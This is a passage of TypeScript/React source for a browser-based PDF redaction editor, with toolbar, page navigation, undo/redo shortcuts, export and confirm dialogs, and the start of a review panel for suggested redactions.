+  // Keyboard and switch users can't drag, so "Add box" places a box they can
+  // then move with the arrow keys. Focus goes to the new box.
+  const focusBox = useRef<string | null>(null);
+  function addBoxWithKeyboard() {
+    const id = newId();
+    focusBox.current = id;
+    edit({ type: 'add', rect: { id, page: viewer.currentPage, rect: { x: 0.35, y: 0.45, width: 0.3, height: 0.05 }, source: 'manual' } });
+    edit({ type: 'select', id });
+  }
+  useEffect(() => {
+    const id = focusBox.current;
+    if (!id) return;
+    const el = document.querySelector<HTMLElement>(`[data-box-id="${id}"]`);
+    if (el) {
+      el.focus();
+      focusBox.current = null;
+    }
+  }, [redactions]);
+
+  function accept(list: DetectionCandidate[]) {
+    // One undo step for the whole batch.
+    edit({
+      type: 'addMany',
+      rects: list.flatMap((c) =>
+        c.rects.map((rect) => ({ id: newId(), page: c.page, rect, source: 'detection' as const, detectionId: c.id })),
+      ),
+    });
+    setRejected((prev) => {
+      const next = new Set(prev);
+      list.forEach((c) => next.delete(c.id));
+      return next;
+    });
+  }
+
+  /** Scrolls to a finding (its outline, or its box once marked) and makes it pulse. */
+  function showFinding(c: DetectionCandidate) {
+    setSheet(null);
+    goTo(c.page);
+    setHighlightId(c.id);
+    window.clearTimeout(highlightTimer.current);
+    highlightTimer.current = window.setTimeout(() => setHighlightId(null), 2000);
+    requestAnimationFrame(() => {
+      const el = document.querySelector(`[data-candidate-id="${CSS.escape(c.id)}"], [data-detection-id="${CSS.escape(c.id)}"]`);
+      el?.scrollIntoView({ block: 'center', inline: 'center' });
+    });
+  }
+
+  // Closing throws away boxes that only live in memory, so ask first.
+  // With "Remember my boxes" on they are already saved, so no need.
+  const hasWork =
+    redactions.present.boxes.length > 0 || Object.values(redactions.present.pages).some((p) => p.turn !== 0 || p.removed);
+  const toolStrip = useScrollHint();
+  const mustConfirmClose = hasWork && !remember;
+  function requestClose() {
+    if (mustConfirmClose) setConfirm('close');
+    else onClose();
+  }
+  // Reloading or closing the tab would lose the same work.
+  useEffect(() => {
+    if (!mustConfirmClose) return;
+    const warn = (e: BeforeUnloadEvent) => {
+      if (!isOpeningExternalApp()) e.preventDefault();
+    };
+    window.addEventListener('beforeunload', warn);
+    return () => window.removeEventListener('beforeunload', warn);
+  }, [mustConfirmClose]);
+
+  // Keyboard shortcuts: Ctrl/Cmd+Z undo, Ctrl/Cmd+Shift+Z or Ctrl+Y redo,
+  // Delete/Backspace removes the selected box, Escape deselects.
+  useEffect(() => {
+    function onKey(e: KeyboardEvent) {
+      const target = e.target as HTMLElement | null;
+      if (target && (target.tagName === 'INPUT' || target.tagName === 'TEXTAREA' || target.isContentEditable)) return;
+      const mod = e.ctrlKey || e.metaKey;
+      const key = e.key.toLowerCase();
+      if (mod && key === 'z') {
+        e.preventDefault();
+        edit({ type: e.shiftKey ? 'redo' : 'undo' });
+      } else if (mod && key === 'y') {
+        e.preventDefault();
+        edit({ type: 'redo' });
+      } else if ((e.key === 'Delete' || e.key === 'Backspace') && redactions.selectedId) {
+        e.preventDefault();
+        edit({ type: 'delete', id: redactions.selectedId });
+      } else if (e.key === 'Escape') {
+        edit({ type: 'select', id: null });
+        setSheet(null);
+      }
+    }
+    window.addEventListener('keydown', onKey);
+    return () => window.removeEventListener('keydown', onKey);
+  }, [redactions.selectedId]);
+
+  useEffect(() => {
+    const el = scroller.current;
+    if (!el) return;
+    const ro = new ResizeObserver(([entry]) => setAvailableWidth(entry.contentRect.width));
+    ro.observe(el);
+    return () => ro.disconnect();
+  }, []);
+
+  // Keep "Page X of Y" in sync with whichever page is most visible.
+  useEffect(() => {
+    const root = scroller.current;
+    if (!root) return;
+    const ratios = new Map<number, number>();
+    const io = new IntersectionObserver(
+      (entries) => {
+        for (const e of entries) ratios.set(Number((e.target as HTMLElement).dataset.page), e.intersectionRatio);
+        if (scrollingToPage.current) return;
+        let best = -1;
+        let bestRatio = 0;
+        for (const [page, ratio] of ratios) {
+          if (ratio > bestRatio) {
+            best = page;
+            bestRatio = ratio;
+          }
+        }
+        if (best >= 0) dispatch({ type: 'pageVisible', page: best });
+      },
+      { root, threshold: [0, 0.25, 0.5, 0.75, 1] },
+    );
+    pageRefs.current.forEach((el) => el && io.observe(el));
+    return () => io.disconnect();
+  }, [info.pageCount]);
+
+  function goTo(page: number) {
+    const target = Math.max(0, Math.min(info.pageCount - 1, page));
+    dispatch({ type: 'goto', page: target });
+    scrollingToPage.current = true;
+    pageRefs.current[target]?.scrollIntoView({ block: 'start' });
+    window.setTimeout(() => (scrollingToPage.current = false), 150);
+  }
+
+  const columnWidth = Math.max(0, Math.min(availableWidth - SIDE_PADDING * 2, MAX_FIT_WIDTH));
+  const boxCount = redactions.present.boxes.length;
+  // "Review (0)" read like "nothing found", so say what the number means.
+  const reviewLabel =
+    scan.status !== 'done' || candidates.length === 0 ? 'Review' : pendingCount > 0 ? `Review (${pendingCount} left)` : 'Review (all done)';
+  const currentRemoved = isRemoved(viewer.currentPage);
+
+  const thumbnails = (
+    <Thumbnails
+      proxy={proxy}
+      pages={pages}
+      boxes={redactions.present.boxes}
+      removed={isRemoved}
+      current={viewer.currentPage}
+      onGo={(p) => {
+        goTo(p);
+        setSheet(null);
+      }}
+    />
+  );
+
+  return (
+    <div className="flex min-h-0 flex-1 flex-col bg-paper">
+      {/* Top bar: which file, which page, and the way out. Export is the
+          main action, so it sits where the eye ends; Close is a separate X at
+          the far edge. */}
+      <div className="ed-dark flex h-13 shrink-0 items-center gap-1 border-b border-black/40 bg-night px-2 sm:gap-2 sm:px-3">
+        {/* The logo goes home, like on any site. With unsaved work it asks first
+            (the same question as Close), so a stray click can't lose boxes. */}
+        <button
+          type="button"
+          onClick={requestClose}
+          aria-label="Redacty home page"
+          data-tip="Home"
+          data-tip-align="start"
+          className="hidden shrink-0 rounded-sm bg-cream px-2 py-0.5 text-case-ink lg:block"
+        >
+          <Wordmark />
+        </button>
+        <p className="min-w-0 flex-1 truncate pl-1 font-mono text-[14px]" title={info.fileName}>
+          {info.fileName}
+        </p>
+        <nav aria-label="Page navigation" className="flex shrink-0 items-center">
+          <ToolbarButton icon="chevronLeft" label="Previous page" disabled={viewer.currentPage === 0} onClick={() => goTo(viewer.currentPage - 1)} />
+          <span className="min-w-[5.5rem] text-center text-sm tabular-nums" aria-live="polite" data-testid="page-indicator">
+            Page {viewer.currentPage + 1} of {info.pageCount}
+          </span>
+          <ToolbarButton
+            icon="chevronRight"
+            label="Next page"
+            disabled={viewer.currentPage >= info.pageCount - 1}
+            onClick={() => goTo(viewer.currentPage + 1)}
+          />
+        </nav>
+        <span className="hidden xl:contents">
+          <button type="button" onClick={onPrivacy} className={`${btn.quiet} text-ink-2`}>
+            How privacy works
+          </button>
+        </span>
+        <span className="hidden shrink-0 md:contents">
+          <button type="button" onClick={() => setExportOpen(true)} className={btn.gold}>
+            <Icon name="download" className="size-[18px]" />
+            Export redacted PDF
+          </button>
+        </span>
+        <span aria-hidden className="mx-0.5 h-6 w-px bg-rule" />
+        <button type="button" onClick={requestClose} aria-label="Close" data-tip="Close this PDF" data-tip-align="end" className={`${btn.icon} shrink-0`}>
+          <Icon name="close" className="size-5" />
+        </button>
+      </div>
+
+      {/* Tools. Left to right: how a drag behaves, the things you press often
+          (undo, redo), then one-time actions for the page you're on, then
+          view controls. Icons explain themselves on hover; on phones each has
+          a label underneath. */}
+      <div
+        ref={toolStrip.ref}
+        onScroll={toolStrip.update}
+        style={toolStrip.style}
+        role="toolbar"
+        aria-label="Redaction tools"
+        className="flex shrink-0 items-center gap-1 overflow-x-auto border-b border-manila-edge bg-manila px-2 py-1 text-sm sm:px-3 md:h-12 md:overflow-visible md:py-0"
+      >
+        <div role="group" aria-label="Pointer mode" className="hidden rounded-[var(--radius-ctl)] p-0.5 ring-1 ring-rule-strong ring-inset md:flex">
+          <SegmentButton pressed={!drawMode} onClick={() => setDrawMode(false)} title="Click boxes to select, move and resize them" icon="pointer">
+            Select
+          </SegmentButton>
+          <SegmentButton pressed={drawMode} onClick={() => setDrawMode(true)} title="Drag on a page to draw a black box" icon="draw">
+            Draw boxes
+          </SegmentButton>
+        </div>
+        <div role="group" aria-label="History" className="hidden items-center md:flex">
+          <ToolDivider />
+          <ToolButton icon="undo" label="Undo" tip="Undo (Ctrl+Z)" disabled={!canUndo(redactions)} onClick={() => edit({ type: 'undo' })} />
+          <ToolButton icon="redo" label="Redo" tip="Redo (Ctrl+Shift+Z)" disabled={!canRedo(redactions)} onClick={() => edit({ type: 'redo' })} />
+        </div>
+        <ToolDivider className="hidden md:block" />
+        <div role="group" aria-label={`Page ${viewer.currentPage + 1} tools`} className="flex items-center gap-0.5">
+          <span className="hidden px-1 font-mono text-[12px] tracking-[0.14em] whitespace-nowrap text-ink-2 uppercase lg:inline">Page {viewer.currentPage + 1}</span>
+          <ToolButton
+            icon="rotateLeft"
+            short="Turn left"
+            label={`Turn page ${viewer.currentPage + 1} left`}
+            tip="Turn this page left"
+            disabled={currentRemoved}
+            onClick={() => edit({ type: 'turnPage', page: viewer.currentPage, by: -90 })}
+          />
+          <ToolButton
+            icon="rotateRight"
+            short="Turn right"
+            label={`Turn page ${viewer.currentPage + 1} right`}
+            tip="Turn this page right"
+            disabled={currentRemoved}
+            onClick={() => edit({ type: 'turnPage', page: viewer.currentPage, by: 90 })}
+          />
+          <ToolButton
+            icon="blackOutPage"
+            short="Black out"
+            label={`Black out page ${viewer.currentPage + 1}`}
+            tip="Black out this whole page"
+            disabled={currentRemoved}
+            onClick={() =>
+              edit({ type: 'add', rect: { id: newId(), page: viewer.currentPage, rect: { x: 0, y: 0, width: 1, height: 1 }, source: 'manual' } })
+            }
+          />
+          <ToolButton
+            icon="eraser"
+            short="Clear page"
+            label={`Clear page ${viewer.currentPage + 1}`}
+            tip="Remove the boxes on this page"
+            disabled={boxesOnPage(redactions, viewer.currentPage).length === 0}
+            onClick={() => edit({ type: 'clearPage', page: viewer.currentPage })}
+          />
+          {currentRemoved ? (
+            <ToolButton
+              icon="restorePage"
+              short="Put back"
+              label={`Put page ${viewer.currentPage + 1} back`}
+              tip="Put this page back in the export"
+              onClick={() => edit({ type: 'setRemoved', page: viewer.currentPage, removed: false })}
+            />
+          ) : (
+            <ToolButton
+              icon="removePage"
+              short="Leave out"
+              label={`Remove page ${viewer.currentPage + 1}`}
+              tip={keptPages.length > 1 ? 'Leave this page out of the export' : "Can't leave out the only page"}
+              disabled={keptPages.length <= 1}
+              onClick={() => edit({ type: 'setRemoved', page: viewer.currentPage, removed: true })}
+            />
+          )}
+        </div>
+        <ToolDivider />
+        <ToolButton icon="addBox" short="Add box" label="Add box" tip="Add a box (move it with the arrow keys)" onClick={addBoxWithKeyboard} />
+        <ToolButton icon="clearAll" short="Clear all" label="Clear all" tip="Remove every box (asks first)" disabled={boxCount === 0} onClick={() => setConfirm('clearAll')} />
+        <span className="md:hidden">
+          <ToolButton icon="redo" short="Redo" label="Redo" disabled={!canRedo(redactions)} onClick={() => edit({ type: 'redo' })} />
+        </span>
+        <span className="ml-auto shrink-0 px-2 text-[13px] whitespace-nowrap text-ink-2 tabular-nums" aria-live="polite" data-testid="box-count">
+          {boxCount === 1 ? '1 box' : `${boxCount} boxes`}
+        </span>
+        <div className="hidden items-center md:flex" role="group" aria-label="Zoom">
+          <ToolbarButton icon="zoomOut" label="Zoom out" disabled={viewer.zoom <= MIN_ZOOM} onClick={() => dispatch({ type: 'zoomOut' })} small />
+          <button
+            type="button"
+            onClick={() => dispatch({ type: 'zoomFit' })}
+            className="h-8 min-w-12 rounded-[var(--radius-ctl)] px-1.5 text-[13px] tabular-nums hover:bg-shade"
+            aria-label="Fit page to width"
+            data-tip="Fit page to width"
+            data-testid="zoom-level"
+          >
+            {Math.round(viewer.zoom * 100)}%
+          </button>
+          <ToolbarButton icon="zoomIn" label="Zoom in" disabled={viewer.zoom >= MAX_ZOOM} onClick={() => dispatch({ type: 'zoomIn' })} small />
+        </div>
+        <span className="hidden md:contents">
+          <ToolDivider />
+          <PanelToggle pressed={thumbsOpen} onClick={() => setThumbsOpen((o) => !o)}>
+            Pages
+          </PanelToggle>
+          <PanelToggle pressed={panelOpen} onClick={() => setPanelOpen((o) => !o)}>
+            {reviewLabel}
+          </PanelToggle>
+        </span>
+      </div>
+
+      <div className="relative flex min-h-0 flex-1">
+        {/* Page thumbnails: a side column on larger screens, a full-screen list on phones. */}
+        <aside
+          aria-label="Page thumbnails"
+          className={[
+            'border-rule bg-paper',
+            thumbsOpen ? 'md:static md:flex md:w-40 md:shrink-0 md:flex-col md:border-r' : 'md:hidden',
+            sheet === 'pages' ? 'fade-in fixed inset-0 z-30 flex flex-col' : 'hidden',
+          ].join(' ')}
+        >
+          <SheetHeader title="Pages" onClose={() => setSheet(null)} />
+          <div className="min-h-0 flex-1">{thumbnails}</div>
+        </aside>
+
+        <div ref={scroller} className="min-h-0 flex-1 overflow-auto bg-desk" data-testid="page-scroller">
+          {columnWidth > 0 && (
+            <div className="flex w-max min-w-full flex-col items-center gap-6 py-6" style={{ paddingInline: SIDE_PADDING }}>
+              {savedWork && (
+                <div
+                  role="region"
+                  aria-label="Earlier work on this file"
+                  data-testid="restore-banner"
+                  className="fade-in flex w-full max-w-xl flex-wrap items-center gap-3 bg-sticky p-3 text-sm text-case-ink shadow-[0_6px_16px_rgb(0_0_0/0.35)] -rotate-[0.4deg]"
+                >
+                  <p className="mr-auto">
+                    You worked on this file here on {new Date(savedWork.savedAt).toLocaleDateString()}. Bring back your{' '}
+                    {savedWork.boxes.length} {savedWork.boxes.length === 1 ? 'box' : 'boxes'}?
+                  </p>
+                  <button
+                    type="button"
+                    onClick={() => {
+                      edit({ type: 'restore', snapshot: { boxes: savedWork.boxes, pages: savedWork.pages } });
+                      setSavedWork(null);
+                    }}
+                    className={`${btn.secondary} ${btn.small}`}
+                  >
+                    Restore
+                  </button>
+                  <button type="button" onClick={() => setSavedWork(null)} className={`${btn.quiet} ${btn.small}`}>
+                    Start fresh
+                  </button>
+                </div>
+              )}
+              {pages.map((page) => {
+                const scale = fitWidthScale(page, columnWidth) * viewer.zoom;
+                const size = displayedSizePt(page);
+                return (
+                  <div
+                    key={page.index}
+                    ref={(el) => {
+                      pageRefs.current[page.index] = el;
+                    }}
+                    data-page={page.index}
+                    className="scroll-mt-4"
+                  >
+                    <p className="mb-1.5 font-mono text-[12px] tracking-[0.14em] text-chalk-dim uppercase">Page {page.index + 1}</p>
+                    <div className="relative shadow-[0_2px_4px_rgb(0_0_0/0.3),0_14px_32px_rgb(0_0_0/0.4)]">
+                      <PageView
+                        proxy={proxy}
+                        page={page}
+                        cssWidth={size.width * scale}
+                        cssHeight={size.height * scale}
+                        scale={scale}
+                        scrollRoot={scroller}
+                      >
+                        <RedactionLayer
+                          page={page}
+                          boxes={boxesOnPage(redactions, page.index)}
+                          selectedId={redactions.selectedId}
+                          drawMode={drawMode}
+                          suggestions={candidates.filter((c) => c.page === page.index && statusOf(c) === 'pending')}
+                          imageRegions={uncheckedImages(page.index)}
+                          highlightId={highlightId}
+                          onAdd={(rect) =>
+                            edit({ type: 'add', rect: { id: newId(), page: page.index, rect, source: 'manual' } })
+                          }
+                          onSelect={(id) => edit({ type: 'select', id })}
+                          onDelete={(id) => edit({ type: 'delete', id })}
+                          onUpdate={(id, rect) => edit({ type: 'update', id, rect })}
+                          onAcceptSuggestion={(c) => accept([c])}
+                        />
+                      </PageView>
+                      {isRemoved(page.index) && (
+                        <div
+                          data-testid={`removed-${page.index + 1}`}
+                          className="absolute inset-0 z-20 flex flex-col items-center justify-center gap-3 bg-paper/95 text-sm"
+                        >
+                          <p className="font-semibold">Removed from the export</p>
+                          <button
+                            type="button"
+                            onClick={() => edit({ type: 'setRemoved', page: page.index, removed: false })}
+                            className={btn.secondary}
+                          >
+                            Put page {page.index + 1} back
+                          </button>
+                        </div>
+                      )}
+                    </div>
+                  </div>
+                );
+              })}
+            </div>
+          )}
+        </div>
+
+        {/* Review: a side column on larger screens, full screen on phones. */}
+        <aside
+          id="suggestions"
+          aria-label="Suggested redactions"
+          className={[
+            'overflow-y-auto border-rule bg-paper',
+            panelOpen ? 'md:static md:block md:w-[340px] md:shrink-0 md:border-l lg:w-[380px]' : 'md:hidden',
+            sheet === 'findings' ? 'fade-in fixed inset-0 z-30 block' : 'hidden',
+          ].join(' ')}
+        >
+          <SheetHeader title="Review" onClose={() => setSheet(null)} />
+          <SuggestionsPanel
+            scan={scan}
+            barcodes={barcodes}
+            candidates={candidates}
+            ocr={ocr}
+            onRunOcr={() => void runOcr(ocr.status === 'error' && ocr.deep)}
+            onDeepScan={() => void runOcr(true)}
+            statusOf={statusOf}
+            onAccept={accept}
+            onReject={(c) => setRejected((prev) => new Set(prev).add(c.id))}
+            onRestore={(c) =>
+              setRejected((prev) => {
+                const next = new Set(prev);
+                next.delete(c.id);
+                return next;
+              })
+            }
+            onShow={showFinding}
+          />
+          <RememberSetting enabled={remember} onChange={setRemember} />
+        </aside>
+      </div>
+
+      {/* Phone action bar: the main steps, where a thumb can reach them. */}
+      <nav aria-label="Main actions" className="ed-dark grid grid-cols-5 border-t border-black/40 bg-night pb-[env(safe-area-inset-bottom)] md:hidden">
+        <BottomButton icon="pages" onClick={() => setSheet((s) => (s === 'pages' ? null : 'pages'))} pressed={sheet === 'pages'}>
+          Pages
+        </BottomButton>
+        <BottomButton icon="draw" onClick={() => setDrawMode((d) => !d)} pressed={drawMode} label="Draw boxes">
+          {drawMode ? 'Drawing' : 'Draw'}
+        </BottomButton>
+        <BottomButton icon="undo" onClick={() => edit({ type: 'undo' })} disabled={!canUndo(redactions)}>
+          Undo
+        </BottomButton>
+        <BottomButton
+          icon="review"
+          onClick={() => setSheet((s) => (s === 'findings' ? null : 'findings'))}
+          pressed={sheet === 'findings'}
+          label={reviewLabel}
+          badge={scan.status === 'done' && pendingCount > 0 ? pendingCount : undefined}
+        >
+          Review
+        </BottomButton>
+        <BottomButton icon="download" onClick={() => setExportOpen(true)} primary label="Export redacted PDF">
+          Export
+        </BottomButton>
+      </nav>
+
+      {exportOpen && (
+        <ExportDialog
+          fileName={info.fileName}
+          pageCount={keptPages.length}
+          boxCount={boxCount}
+          pendingSuggestions={pendingCount}
+          progress={exportProgress}
+          error={exportError}
+          onStart={startExport}
+          onCancel={() => exportAbort.current?.abort()}
+          onClose={closeExport}
+          onReview={() => {
+            closeExport();
+            setPanelOpen(true);
+            if (window.innerWidth < 768) setSheet('findings');
+          }}
+        />
+      )}
+      {exportResult && <OutputPreview result={exportResult} onBack={() => setExportResult(null)} />}
+      {confirm === 'clearAll' && (
+        <ConfirmDialog
+          title={`Remove all ${boxCount} ${boxCount === 1 ? 'box' : 'boxes'}?`}
+          body="Every box on every page will be removed. You can bring them back with Undo."
+          confirmLabel="Remove all boxes"
+          onCancel={() => setConfirm(null)}
+          onConfirm={() => {
+            edit({ type: 'clearAll' });
+            setConfirm(null);
+          }}
+        />
+      )}
+      {confirm === 'close' && (
+        <ConfirmDialog
+          title="Close without exporting?"
+          body={`Your ${boxCount === 1 ? 'box' : `${boxCount} boxes`} and page changes will be lost. Nothing has been saved or uploaded.`}
+          confirmLabel="Discard and close"
+          onCancel={() => setConfirm(null)}
+          onConfirm={() => {
+            setConfirm(null);
+            onClose();
+          }}
+        />
+      )}
+    </div>
+  );
+}
+
+function ToolbarButton(props: { icon: IconName; label: string; disabled?: boolean; onClick: () => void; small?: boolean }) {
+  return (
+    <button
+      type="button"
+      aria-label={props.label}
+      data-tip={props.label}
+      disabled={props.disabled}
+      onClick={props.onClick}
+      className={props.small ? `${btn.icon} size-8` : btn.icon}
+    >
+      <Icon name={props.icon} className={props.small ? 'size-[18px]' : 'size-5'} />
+    </button>
+  );
+}
+
+function SegmentButton(props: { pressed: boolean; onClick: () => void; title: string; icon: IconName; children: React.ReactNode }) {
+  return (
+    <button
+      type="button"
+      aria-pressed={props.pressed}
+      data-tip={props.title}
+      data-tip-align="start"
+      onClick={props.onClick}
+      className={[
+        'inline-flex h-7 items-center gap-1.5 rounded-[3px] px-2.5 text-[13px] font-medium',
+        props.pressed ? 'bg-ink text-paper' : 'text-ink hover:bg-shade',
+      ].join(' ')}
+    >
+      <Icon name={props.icon} className="size-4" />
+      {props.children}
+    </button>
+  );
+}
+
+function PanelToggle(props: { pressed: boolean; onClick: () => void; children: React.ReactNode }) {
+  return (
+    <button
+      type="button"
+      aria-pressed={props.pressed}
+      onClick={props.onClick}
+      className={[
+        'h-8 rounded-[var(--radius-ctl)] px-2.5 text-[13px] font-medium',
+        props.pressed ? 'bg-shade text-ink ring-1 ring-rule ring-inset' : 'text-ink-2 hover:bg-shade',
+      ].join(' ')}
+    >
+      {props.children}
+    </button>
+  );
+}
+
+/**
+ * On phones the tool strip scrolls sideways. Fade whichever edge has more
+ * tools behind it, so a cut-off button reads as "swipe for more", not as a
+ * layout bug.
+ */
+function useScrollHint() {
+  const ref = useRef<HTMLDivElement>(null);
+  const [edges, setEdges] = useState({ start: false, end: false });
+  const update = () => {
+    const el = ref.current;
+    if (!el) return;
+    const start = el.scrollLeft > 4;
+    const end = el.scrollLeft + el.clientWidth < el.scrollWidth - 4;
+    setEdges((e) => (e.start === start && e.end === end ? e : { start, end }));
+  };
+  useEffect(() => {
+    const el = ref.current;
+    if (!el) return;
+    update();
+    const ro = new ResizeObserver(update);
+    ro.observe(el);
+    return () => ro.disconnect();
+  }, []);
+  const fade = `linear-gradient(to right, ${edges.start ? 'transparent, black 40px' : 'black'}, ${edges.end ? 'black calc(100% - 48px), transparent' : 'black'})`;
+  const style = edges.start || edges.end ? { maskImage: fade, WebkitMaskImage: fade } : undefined;
+  return { ref, update, style, edges };
+}
+
+function SheetHeader({ title, onClose }: { title: string; onClose: () => void }) {
+  return (
+    <div className="sticky top-0 z-20 flex h-12 items-center justify-between border-b border-rule bg-paper px-4 md:hidden">
+      <h2 className="font-semibold">{title}</h2>
+      <button type="button" onClick={onClose} className={`${btn.secondary} ${btn.small}`}>
+        Done
+      </button>
+    </div>
+  );
+}
+
+function BottomButton(props: {
+  icon: IconName;
+  onClick: () => void;
+  children: React.ReactNode;
+  label?: string;
+  pressed?: boolean;
+  disabled?: boolean;
+  primary?: boolean;
+  badge?: number;
+}) {
+  return (
+    <button
+      type="button"
+      onClick={props.onClick}
+      disabled={props.disabled}
+      aria-pressed={props.pressed}
+      aria-label={props.label}
+      className={[
+        'relative flex min-h-14 flex-col items-center justify-center gap-0.5 text-[12px] font-medium disabled:opacity-40',
+        props.primary ? 'bg-gold font-semibold text-case-ink' : props.pressed ? 'bg-shade text-ink' : 'text-ink-2',
+      ].join(' ')}
+    >
+      <Icon name={props.icon} className="size-5" />
+      {props.children}
+      {props.badge !== undefined && (
+        <span aria-hidden className="absolute top-1.5 right-[calc(50%-1.5rem)] min-w-4 rounded-full bg-stamp px-1 text-[11px] font-semibold text-white tabular-nums">
+          {props.badge}
+        </span>
+      )}
+    </button>
+  );
+}
+
+/** An icon tool: hover label on desktop, a short text label under it on phones. */
+function ToolButton(props: { icon: IconName; label: string; tip?: string; short?: string; disabled?: boolean; onClick: () => void }) {
+  return (
+    <button
+      type="button"
+      aria-label={props.label}
+      data-tip={props.tip ?? props.label}
+      disabled={props.disabled}
+      onClick={props.onClick}
+      className="flex h-12 min-w-12 shrink-0 flex-col items-center justify-center gap-0.5 rounded-[var(--radius-ctl)] px-1.5 text-ink hover:bg-shade disabled:cursor-not-allowed disabled:opacity-35 disabled:hover:bg-transparent md:size-9 md:min-w-0 md:px-0"
+    >
+      <Icon name={props.icon} className="size-5" />
+      <span className="text-[10.5px] leading-none whitespace-nowrap md:hidden">{props.short ?? props.label}</span>
+    </button>
+  );
+}
+
+function ToolDivider({ className = '' }: { className?: string }) {
+  return <span aria-hidden className={`mx-1 h-6 w-px shrink-0 bg-manila-edge ${className}`} />;
+}
+```
+
+## `src/ui/components/SuggestionsPanel.tsx`
+
+```tsx
+import { useState } from 'react';
+import { listPages } from '../../detect/scan';
+import type { ScanState } from '../../state/useScan';
+import type { BarcodeScanState } from '../../state/useBarcodeScan';
+import { CATEGORY_LABELS, CATEGORY_ORDER, type DetectionCandidate } from '../../types/detection';
+import { BRAND, contactHref } from '../../brand';
+import { btn, link, notice } from '../kit';
+import { openingExternalApp } from '../../lib/leaveGuard';
+import { Icon } from '../Icon';
+
+/**
+ * "What did we miss?" opens a pre-filled email to the maker. Nothing
+ * from the document is included: the user only ticks what KIND of detail was
+ * missed. This is the only learning loop, and it's fully voluntary.
+ */
+const MISSED_BODY = `Which kind of detail did ${BRAND.name} miss? Tick any that apply. Please do NOT paste the actual details.
+
+- [ ] Name
+- [ ] Date of birth
+- [ ] Address
+- [ ] Phone or email
+- [ ] Government ID (which one?)
+- [ ] Bank, card or investment account number
+- [ ] Something inside an image or scan
+- [ ] Other:
+
+What kind of document was it? (for example: payslip, bank statement, ID card)
+`;
+const MISSED_URL = contactHref(`${BRAND.name} missed something`, MISSED_BODY);
+
+/** pending = Found (not decided), accepted = Marked (a box will remove it on export), rejected = Ignored. */
+export type CandidateStatus = 'pending' | 'accepted' | 'rejected';
+
+export type OcrState =
+  | { status: 'idle' }
+  | { status: 'running'; done: number; total: number; loadingEngine: boolean; deep?: boolean }
+  | { status: 'done'; found: number; areas: number; deep?: boolean }
+  | { status: 'error'; message: string; offline?: boolean; deep?: boolean };
+
+interface Props {
+  scan: ScanState;
+  barcodes: BarcodeScanState;
+  candidates: DetectionCandidate[];
+  ocr: OcrState;
+  onRunOcr: () => void;
+  /** "Missed something?": read every page again as a picture, more thoroughly. */
+  onDeepScan: () => void;
+  statusOf: (c: DetectionCandidate) => CandidateStatus;
+  onAccept: (candidates: DetectionCandidate[]) => void;
+  onReject: (c: DetectionCandidate) => void;
+  onRestore: (c: DetectionCandidate) => void;
+  onShow: (c: DetectionCandidate) => void;
+}
+
+const STATUS_WORD: Record<CandidateStatus, string> = { pending: 'Suggested', accepted: 'Marked', rejected: 'Ignored' };
+
+/**
+ * The review list. Nothing is redacted until the user marks it (Principle 5),
+ * and the copy never claims the document is clean. Values are shown in full:
+ * the page next to the list shows them anyway.
+ */
+export function SuggestionsPanel(props: Props) {
+  const { scan, barcodes, candidates, ocr, onRunOcr, onDeepScan, statusOf, onAccept, onReject, onRestore, onShow } = props;
+  const [lastShown, setLastShown] = useState<string | null>(null);
+  const [selected, setSelected] = useState<Set<string>>(() => new Set());
+  const [revealed, setRevealed] = useState<Set<string>>(() => new Set());
+  const [missedOpen, setMissedOpen] = useState(false);
+
+  const busy = scan.status === 'scanning' || barcodes.status === 'scanning';
+  const pending = candidates.filter((c) => statusOf(c) === 'pending');
+  const marked = candidates.filter((c) => statusOf(c) === 'accepted').length;
+  const selectedPending = pending.filter((c) => selected.has(c.id));
+
+  const statusLine =
+    scan.status === 'scanning'
+      ? `Checking page ${Math.min(scan.done + 1, scan.total)} of ${scan.total}…`
+      : scan.status === 'error'
+        ? 'Automatic checking failed for this file. Please box sensitive areas yourself.'
+        : barcodes.status === 'scanning'
+          ? `Looking for QR codes, barcodes and photos: page ${barcodes.done + 1} of ${barcodes.total}…`
+          : ocr.status === 'running'
+            ? ocr.deep
+              ? 'Scanning deeper…'
+              : 'Reading text in images…'
+            : candidates.length === 0
+              ? 'Check finished'
+              : pending.length === 0
+                ? `All ${candidates.length} reviewed`
+                : `${pending.length} of ${candidates.length} still to review`;
+
+  function showNext() {
+    const order = [...pending].sort((a, b) => a.page - b.page || a.rects[0].y - b.rects[0].y);
+    if (order.length === 0) return;
+    const i = order.findIndex((c) => c.id === lastShown);
+    const next = order[(i + 1) % order.length];
+    setLastShown(next.id);
+    onShow(next);
+  }
+
+  function toggle(id: string, on: boolean) {
+    setSelected((prev) => {
+      const next = new Set(prev);
+      if (on) next.add(id);
+      else next.delete(id);
+      return next;
+    });
+  }
+
+  return (
+    <div className="flex flex-col text-sm" data-testid="suggestions-panel">
+      <div className="flex items-center gap-3 border-b border-rule px-4 py-3">
+        <div className="min-w-0 flex-1">
+          <h2 className="hidden text-[17px] font-bold tracking-[-0.012em] md:block">Review</h2>
+          <p
+            role={scan.status === 'error' ? 'alert' : 'status'}
+            aria-live="polite"
+            className={scan.status === 'error' ? 'text-error' : 'text-ink-2'}
+            data-testid="findings-summary"
+          >
+            {statusLine}
+            {scan.status === 'done' && candidates.length > 0 && (
+              <span className="sr-only">
+                {' '}
+                ({candidates.length} found, {marked} marked)
+              </span>
+            )}
+          </p>
+          {/* Goal gradient: a bar that fills as each finding is decided. The words above say the same. */}
+          {scan.status === 'done' && candidates.length > 0 && (
+            <div aria-hidden className="mt-2 h-1.5 overflow-hidden rounded-full bg-shade" data-testid="review-progress">
+              <div
+                className={`h-full rounded-full transition-[width] duration-300 ease-out ${pending.length === 0 ? 'bg-pass' : 'bg-ink'}`}
+                style={{ width: `${((candidates.length - pending.length) / candidates.length) * 100}%` }}
+              />
+            </div>
+          )}
+        </div>
+        {scan.status === 'done' && (
+          <button
+            type="button"
+            onClick={() => setMissedOpen((o) => !o)}
+            aria-expanded={missedOpen}
+            disabled={busy || ocr.status === 'running'}
+            className={`${btn.quiet} ${btn.small} shrink-0 underline decoration-dotted underline-offset-4`}
+          >
+            Missed something?
+          </button>
+        )}
+      </div>
+      {missedOpen && scan.status === 'done' && (
+        <MissedCard
+          deepDone={ocr.status === 'done' && !!ocr.deep}
+          onDeepScan={() => {
+            setMissedOpen(false);
+            onDeepScan();
+          }}
+          onClose={() => setMissedOpen(false)}
+        />
+      )}
+
+      {scan.status === 'done' && (
+        <>
+          <div className="flex flex-col gap-3 px-4 pt-3 empty:hidden">
+            <Notices scan={scan} barcodes={barcodes} candidates={candidates} ocr={ocr} onRunOcr={onRunOcr} />
+          </div>
+
